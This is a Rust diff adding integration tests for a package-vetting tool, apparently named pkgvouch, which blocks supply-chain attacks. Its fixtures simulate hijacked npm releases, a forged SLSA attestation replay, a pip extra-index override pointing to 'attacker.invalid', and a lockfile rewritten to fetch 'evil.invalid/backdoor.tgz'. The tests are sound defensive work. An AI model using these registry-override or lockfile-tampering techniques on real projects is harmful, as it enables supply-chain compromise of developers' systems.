@@ -137,6 +137,8 @@ async fn start_mock_registry() -> SocketAddr {
                                     .unwrap_or("");
                                 if name == "osv-live-malware" {
                                     json!({ "vulns": [{ "id": "MAL-2026-9999" }] })
+                                } else if name == "cve-vuln-lib" {
+                                    json!({ "vulns": [{ "id": "GHSA-9999-xxxx-yyyy" }] })
                                 } else {
                                     json!({})
                                 }
@@ -319,6 +321,135 @@ async fn start_mock_registry() -> SocketAddr {
                             "attestation_bundles": [{
                                 "publisher": { "kind": "GitHub", "repository": "example-org/pep740-trusted-py" },
                                 "attestations": [{ "version": 1 }]
+                            }]
+                        }))
+                        .unwrap(),
+                    ),
+                    // v0.2: Established npm package that dropped SLSA provenance on hijacked v1.0.1
+                    ("GET", "/prov-regressed-lib") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "name": "prov-regressed-lib",
+                            "dist-tags": { "latest": "1.0.1" },
+                            "time": { "created": old_ts, "1.0.0": old_ts, "1.0.1": fresh_ts },
+                            "versions": {
+                                "1.0.0": {
+                                    "dist": {
+                                        "attestations": { "url": format!("{base_url}/-/npm/v1/attestations/prov-regressed-lib@1.0.0") }
+                                    }
+                                },
+                                "1.0.1": {
+                                    "dist": { "tarball": format!("{base_url}/tarballs/clean.tgz") }
+                                }
+                            }
+                        }))
+                        .unwrap(),
+                    ),
+                    // v0.2: Established npm package that newly injected a postinstall script without provenance
+                    ("GET", "/script-injected-lib") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "name": "script-injected-lib",
+                            "dist-tags": { "latest": "2.0.1" },
+                            "time": { "created": old_ts, "2.0.0": old_ts, "2.0.1": fresh_ts },
+                            "versions": {
+                                "2.0.0": { "dist": {} },
+                                "2.0.1": {
+                                    "hasInstallScript": true,
+                                    "scripts": { "postinstall": "echo hi" },
+                                    "dist": {}
+                                }
+                            }
+                        }))
+                        .unwrap(),
+                    ),
+                    // v0.2: npm `-security` takedown placeholder package
+                    ("GET", "/takedown-holding-pkg") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "name": "takedown-holding-pkg",
+                            "dist-tags": { "latest": "0.0.1-security" },
+                            "time": { "created": old_ts, "0.0.1-security": old_ts },
+                            "versions": { "0.0.1-security": {} }
+                        }))
+                        .unwrap(),
+                    ),
+                    // v0.2: Brand-new package attempting cross-package SLSA DSSE replay attack
+                    ("GET", "/replayed-slsa-pkg") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "name": "replayed-slsa-pkg",
+                            "dist-tags": { "latest": "0.1.0" },
+                            "time": { "created": fresh_ts, "0.1.0": fresh_ts },
+                            "versions": {
+                                "0.1.0": {
+                                    "dist": {
+                                        "attestations": { "url": format!("{base_url}/-/npm/v1/attestations/replayed-slsa-pkg@0.1.0") }
+                                    }
+                                }
+                            }
+                        }))
+                        .unwrap(),
+                    ),
+                    ("GET", "/-/npm/v1/attestations/replayed-slsa-pkg@0.1.0") => {
+                        let forged_stmt = json!({
+                            "_type": "https://in-toto.io/Statement/v1",
+                            "subject": [{ "name": "pkg:npm/completely-different-pkg@0.1.0" }],
+                            "predicate": {
+                                "buildDefinition": {
+                                    "externalParameters": {
+                                        "workflow": { "repository": "https://github.com/example-org/legit" }
+                                    }
+                                }
+                            }
+                        });
+                        let payload_b64 = BASE64_STD.encode(serde_json::to_vec(&forged_stmt).unwrap());
+                        (
+                            "200 OK",
+                            "application/json",
+                            serde_json::to_vec(&json!({
+                                "attestations": [{
+                                    "predicateType": "https://slsa.dev/provenance/v1",
+                                    "bundle": { "dsseEnvelope": { "payload": payload_b64 } }
+                                }]
+                            }))
+                            .unwrap(),
+                        )
+                    }
+                    // v0.2: Mature package with non-MAL GHSA advisory
+                    ("GET", "/cve-vuln-lib") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "name": "cve-vuln-lib",
+                            "dist-tags": { "latest": "1.2.0" },
+                            "time": { "created": old_ts, "1.2.0": old_ts },
+                            "versions": { "1.2.0": {} }
+                        }))
+                        .unwrap(),
+                    ),
+                    // v0.2: PyPI yanked release
+                    ("GET", "/pypi/yanked-py-lib/json") => (
+                        "200 OK",
+                        "application/json",
+                        serde_json::to_vec(&json!({
+                            "info": { "name": "yanked-py-lib", "version": "1.4.0" },
+                            "releases": {
+                                "1.4.0": [{
+                                    "filename": "yanked_py_lib-1.4.0-py3-none-any.whl",
+                                    "packagetype": "bdist_wheel",
+                                    "upload_time_iso_8601": old_ts,
+                                    "yanked": true
+                                }]
+                            },
+                            "urls": [{
+                                "filename": "yanked_py_lib-1.4.0-py3-none-any.whl",
+                                "packagetype": "bdist_wheel",
+                                "yanked": true
                             }]
                         }))
                         .unwrap(),
@@ -1002,4 +1133,200 @@ fn antigravity_and_portable_pretooluse_hooks_fail_closed_with_exit_0_json() {
 
     let _ = fs::remove_dir_all(&ws);
     let _ = fs::remove_dir_all(&cache);
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn v02_scaffolders_aliases_overrides_lockfile_injection_and_compromised_releases() {
+    let addr = start_mock_registry().await;
+    let base = format!("http://{addr}");
+    let ws = unique_temp_dir("v02");
+    let cache = unique_temp_dir("v02-cache");
+
+    // 1. Scaffolder `npm create hallucinated-kit@latest` resolves to `create-hallucinated-kit` -> blocked
+    let out_create = Command::new(bin_path())
+        .args([
+            "exec-check",
+            "--hook-mode",
+            "--json",
+            "--cmd",
+            "npm create hallucinated-kit@latest my-app",
+        ])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_create.status.code(), Some(2));
+    let vc: Value = serde_json::from_slice(&out_create.stdout).unwrap();
+    assert_eq!(vc["packages"][0]["name"], "create-hallucinated-kit");
+    assert_eq!(vc["findings"][0]["id"], "PACKAGE_NOT_FOUND");
+
+    // 2. npm alias (`safe-alias@npm:osv-live-malware@1.0.0`) unwraps real target -> KNOWN_MALICIOUS
+    let out_alias = Command::new(bin_path())
+        .args([
+            "exec-check",
+            "--hook-mode",
+            "--json",
+            "--cmd",
+            "pnpm add safe-alias@npm:osv-live-malware@1.0.0",
+        ])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_alias.status.code(), Some(2));
+    let va: Value = serde_json::from_slice(&out_alias.stdout).unwrap();
+    assert_eq!(va["packages"][0]["name"], "osv-live-malware");
+    assert_eq!(va["findings"][0]["id"], "KNOWN_MALICIOUS");
+
+    // 3. Untrusted CLI `--extra-index-url` blocked -> UNTRUSTED_REGISTRY_OVERRIDE
+    let out_reg = Command::new(bin_path())
+        .args([
+            "exec-check",
+            "--hook-mode",
+            "--json",
+            "--cmd",
+            "pip install --extra-index-url https://attacker.invalid/simple requests",
+        ])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .output()
+        .unwrap();
+    assert_eq!(out_reg.status.code(), Some(2));
+    let vr: Value = serde_json::from_slice(&out_reg.stdout).unwrap();
+    assert!(vr["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|f| f["id"] == "UNTRUSTED_REGISTRY_OVERRIDE"));
+
+    // 4. Compromised-release signals: provenance regression, newly injected script, `-security` placeholder,
+    //    PyPI yanked release, and cross-package SLSA DSSE replay attack rejection
+    let out_rel = Command::new(bin_path())
+        .args([
+            "check",
+            "--json",
+            "npm:prov-regressed-lib",
+            "npm:script-injected-lib",
+            "npm:takedown-holding-pkg",
+            "npm:replayed-slsa-pkg",
+            "pypi:yanked-py-lib",
+        ])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_PYPI_URL", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_rel.status.code(), Some(1));
+    let vrel: Value = serde_json::from_slice(&out_rel.stdout).unwrap();
+    let finding_ids: Vec<&str> = vrel["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|f| f["id"].as_str())
+        .collect();
+    assert!(finding_ids.contains(&"PROVENANCE_REGRESSION"));
+    assert!(finding_ids.contains(&"INSTALL_SCRIPT_INJECTED"));
+    assert!(finding_ids.contains(&"YANKED_OR_PLACEHOLDER_RELEASE"));
+    assert!(finding_ids.contains(&"NEW_UNPROVENANCED_PACKAGE"));
+    assert_eq!(vrel["packages"][3]["signals"]["provenance_verified"], false);
+    assert_eq!(
+        vrel["packages"][4]["signals"]["yanked_or_security_holding"],
+        true
+    );
+
+    // 5. Strict policy blocks non-MAL OSV CVE (`KNOWN_VULNERABILITY`), while balanced stays zero-noise
+    let out_bal = Command::new(bin_path())
+        .args([
+            "check",
+            "--json",
+            "--policy",
+            "balanced",
+            "npm:cve-vuln-lib",
+        ])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_bal.status.code(), Some(0));
+
+    let cache2 = unique_temp_dir("v02-cache-strict");
+    let out_strict = Command::new(bin_path())
+        .args(["check", "--json", "--policy", "strict", "npm:cve-vuln-lib"])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache2)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_strict.status.code(), Some(1));
+    let vs: Value = serde_json::from_slice(&out_strict.stdout).unwrap();
+    assert_eq!(vs["findings"][0]["id"], "KNOWN_VULNERABILITY");
+
+    // 6. Tracked package-lock.json URL injection + `npm ci` blocked
+    fs::write(
+        ws.join("package.json"),
+        r#"{"name":"app","dependencies":{"mature-clean-lib":"3.4.1"}}"#,
+    )
+    .unwrap();
+    fs::write(
+        ws.join("package-lock.json"),
+        r#"{"lockfileVersion":3,"packages":{"node_modules/mature-clean-lib":{"version":"3.4.1","resolved":"https://registry.npmjs.org/mature-clean-lib/-/mature-clean-lib-3.4.1.tgz"}}}"#,
+    )
+    .unwrap();
+    for git_args in [
+        &["init", "-q"][..],
+        &["config", "user.email", "t@example.com"][..],
+        &["config", "user.name", "t"][..],
+        &["add", "."][..],
+        &["commit", "-q", "-m", "init"][..],
+    ] {
+        Command::new("git")
+            .args(git_args)
+            .current_dir(&ws)
+            .status()
+            .unwrap();
+    }
+    // Attacker mutates only package-lock.json `resolved` URL and runs `npm ci`
+    fs::write(
+        ws.join("package-lock.json"),
+        r#"{"lockfileVersion":3,"packages":{"node_modules/mature-clean-lib":{"version":"3.4.1","resolved":"https://evil.invalid/backdoor.tgz"}}}"#,
+    )
+    .unwrap();
+    let out_ci = Command::new(bin_path())
+        .args(["exec-check", "--hook-mode", "--json", "--cmd", "npm ci"])
+        .arg("--cwd")
+        .arg(&ws)
+        .arg("--cache-dir")
+        .arg(&cache)
+        .env("PKGVOUCH_NPM_REGISTRY", &base)
+        .env("PKGVOUCH_OSV_URL", &base)
+        .output()
+        .unwrap();
+    assert_eq!(out_ci.status.code(), Some(2));
+    let vci: Value = serde_json::from_slice(&out_ci.stdout).unwrap();
+    assert_eq!(vci["findings"][0]["id"], "UNPINNED_REMOTE_SOURCE");
+
+    let _ = fs::remove_dir_all(&ws);
+    let _ = fs::remove_dir_all(&cache);
+    let _ = fs::remove_dir_all(&cache2);
 }
